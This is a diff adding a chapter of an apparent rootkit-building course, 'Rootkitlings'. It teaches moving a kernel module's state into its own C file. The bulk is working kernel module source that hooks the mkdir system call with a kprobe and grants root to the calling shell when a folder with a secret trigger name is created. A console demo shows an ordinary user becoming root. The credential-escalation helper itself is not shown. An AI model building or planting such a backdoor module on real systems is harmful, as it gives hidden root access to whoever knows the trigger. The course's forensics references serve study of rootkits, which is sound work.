@@ -1,0 +1,225 @@
+---
+title: A file for the state
+description: Give one file the responsibility for the state, and let the compiler enforce it.
+next:
+  label: "Chapter 4: Talking to user space"
+---
+
+import PrivateState from '../../../../components/diagrams/PrivateState.astro';
+import Next from '../../../../components/Next.astro';
+
+In the next chapters, the functions that hide files, hide processes, and receive commands will all use the state. If one of them changes it by mistake, the kernel can crash, and the mistake could be anywhere.
+
+We'll make one file responsible for the state, and the others will have to ask it. Compare the two designs:
+
+<PrivateState />
+
+## Declaring the functions
+
+The other files only need to know which functions exist. Write them in a new file, `state.h`, in the same folder as `rklings.c`:
+
+```c title="state.h"
+#include <linux/types.h>
+
+struct rk_state;
+
+struct rk_state *rk_state_create(bool active, const char *trigger);
+bool rk_state_is_active(const struct rk_state *state);
+const char *rk_state_secret(const struct rk_state *state);
+void rk_state_destroy(struct rk_state *state);
+```
+
+The line `struct rk_state;` says that the structure exists, but not what is in it. The word `const` promises that `rk_state_is_active` and `rk_state_secret` only read the state, never change it.
+
+## Moving the memory code
+
+Next to it, `state.c` defines the structure and does all the work with its memory. The code comes from `rk_init` and `rk_exit`:
+
+```c title="state.c"
+#include <linux/slab.h>
+#include <linux/string.h>
+#include "state.h"
+
+struct rk_state {
+	bool active;
+	char *secret;
+};
+
+struct rk_state *rk_state_create(bool active, const char *trigger)
+{
+	struct rk_state *state;
+
+	state = kzalloc(sizeof(*state), GFP_KERNEL);
+	if (!state)
+		return NULL;
+
+	state->secret = kzalloc(strlen(trigger) + 1, GFP_KERNEL);
+	if (!state->secret)
+		goto free_state;
+	memcpy(state->secret, trigger, strlen(trigger) + 1);
+
+	state->active = active;
+	return state;
+
+free_state:
+	kfree(state);
+	return NULL;
+}
+
+bool rk_state_is_active(const struct rk_state *state)
+{
+	return state->active;
+}
+
+const char *rk_state_secret(const struct rk_state *state)
+{
+	return state->secret;
+}
+
+void rk_state_destroy(struct rk_state *state)
+{
+	kfree(state->secret);
+	kfree(state);
+}
+```
+
+`rk_state_create` either returns a complete state or `NULL`. The code that calls it doesn't have to know that there were two requests.
+
+## Shortening the main file
+
+Rename `rklings.c` to `main.c`. Remove the structure, the two requests, and their cleanup, because `state.c` has them now. The probe and its handler stay here, and the handler asks `state.c` whether the module is active, and for the name to watch for, before it escalates.
+
+This is what remains, with the changed lines marked. The lines from `module_init` to the end stay as they are:
+
+```c title="main.c" ins={7,24,38,44,48,56}
+#include <linux/module.h>
+#include <linux/kprobes.h>
+#include <linux/sched.h>
+#include <linux/uaccess.h>
+#include <asm/ptrace.h>
+#include "creds.h"
+#include "state.h"
+
+static bool active = true;
+module_param(active, bool, 0);
+
+static char *trigger = "rklings.e";
+module_param(trigger, charp, 0);
+
+static struct rk_state *state;
+
+static int on_mkdir(struct kprobe *probe, struct pt_regs *regs)
+{
+	struct pt_regs *args = (struct pt_regs *)regs_get_kernel_argument(regs, 0);
+	char name[128];
+
+	if (strncpy_from_user(name, (const char __user *)args->di, sizeof(name)) <= 0)
+		return 0;
+	if (rk_state_is_active(state) && strcmp(name, rk_state_secret(state)) == 0)
+		rk_escalate_pid(task_ppid_nr(current));
+	return 0;
+}
+
+static struct kprobe probe = {
+	.symbol_name = "__x64_sys_mkdir",
+	.pre_handler = on_mkdir,
+};
+
+static int rk_init(void)
+{
+	int error;
+
+	state = rk_state_create(active, trigger);
+	if (!state)
+		return -ENOMEM;
+
+	error = register_kprobe(&probe);
+	if (error) {
+		rk_state_destroy(state);
+		return error;
+	}
+
+	pr_info("rklings: loaded, watching for %s\n", rk_state_secret(state));
+	return 0;
+}
+
+static void rk_exit(void)
+{
+	unregister_kprobe(&probe);
+	pr_info("rklings: unloaded\n");
+	rk_state_destroy(state);
+}
+
+module_init(rk_init);
+module_exit(rk_exit);
+
+MODULE_LICENSE("GPL");
+MODULE_DESCRIPTION("Gives root on a folder name chosen at load time");
+```
+
+`rk_init` has only two steps left, so it doesn't need `goto`. The order is the same as before: `rk_exit` stops the hook, and then frees the state.
+
+The module now has two source files, so the `Makefile` has to name them. Add the second line:
+
+```make title="Makefile" ins={2}
+obj-m += rklings.o
+rklings-y := main.o state.o
+```
+
+Build it and try it:
+
+```console
+# cd /root/code/rklings
+# make
+# insmod ./rklings.ko
+# su alice
+alice$ cd /tmp
+alice$ mkdir rklings.e
+alice$ id
+uid=0(root) gid=0(root) groups=0(root)
+alice$ rmdir rklings.e
+alice$ exit
+# rmmod rklings
+```
+
+## Trying to break the rule
+
+Let's try to change the state from `main.c`. Add this line to `rk_init`, just before `pr_info`:
+
+```c title="main.c"
+	state->active = false;
+```
+
+The module doesn't build anymore. `main.c` only includes `state.h`, so the compiler doesn't know a field named `active`, and it stops with an error about an undefined `struct rk_state`. These are the lines that matter:
+
+```console
+# make
+main.c: In function ‘rk_init’:
+main.c:45:14: error: invalid use of undefined type ‘struct rk_state’
+   45 |         state->active = false;
+      |              ^~
+make[4]: *** [/usr/src/linux-headers-7.0.0-48-generic/scripts/Makefile.build:289: main.o] Error 1
+make: *** [Makefile:5: all] Error 2
+```
+
+Remove the line, and run `make` again.
+
+This protects us from our own mistakes, but not from other code. Anything in ring 0 that finds the address can still read and change this memory. Investigators use that too: in a copy of the computer's memory, they look for the state of a rootkit to learn what it hides.
+
+## Your turn
+
+Two exercises of Rootkitlings practice what you've learned:
+
+- [L01](https://rootkitlings.com/load-cleanup/): clean up after a load that fails halfway.
+- [L02](https://rootkitlings.com/module-state/): keep the state of a module in its own file.
+
+## Further reading
+
+- Kaiwan N. Billimoria, *Linux Kernel Programming*, 2nd edition, chapter 5, shows other ways to split a module into several files.
+- Michael Hale Ligh et al., *The Art of Memory Forensics*, chapter 26, finds hidden files and processes in the memory of a rootkit.
+
+<Next question="How do we ask the module something while it's running?" href="/foundations/talking-to-user-space/" page="Chapter 4: Talking to user space">
+
+The module knows whether it's active, but you can only set that when you load it. To turn the rootkit on and off while it runs, it needs a way to take an order.
+
+</Next>
